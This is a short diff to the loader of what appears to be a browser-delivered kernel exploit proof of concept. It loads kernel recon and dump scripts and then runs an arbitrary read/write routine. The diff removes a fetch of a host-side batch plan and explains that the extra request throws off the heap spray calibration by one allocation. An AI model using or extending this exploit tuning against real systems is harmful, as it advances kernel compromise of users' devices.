@@ -92,16 +92,10 @@ async function main() {
   await load_script('src/poc/kernel_recon.js');
   await load_script('src/poc/kernel_dump.js');
 
-  // host-controlled batch selection: /zeta/plan.json = {"mode":"full|leak1|..."}
-  // The chain's heap layout is calibrated; oversized batches break it
-  // (THENABLE_STAGE_BOUNDS), so each plan stays near the known-good size.
-  try {
-    const plan_response = await fetch('/zeta/plan.json', { cache: 'no-store' });
-    if (plan_response.ok) {
-      const plan = await plan_response.json();
-      if (plan && plan.mode) window.KRECON_PLAN = String(plan.mode);
-    }
-  } catch (ignore_plan) {}
+  // NOTE: no runtime fetch for the batch plan — one extra XHR before the
+  // spray shifts the calibration by exactly one allocation (live finding:
+  // CAL_INDEX_DRIFT got=1509 want=1510, every boot). The plan is a const in
+  // kernel_recon.js, edited host-side between boots instead.
 
   const result = await arw_main();
 
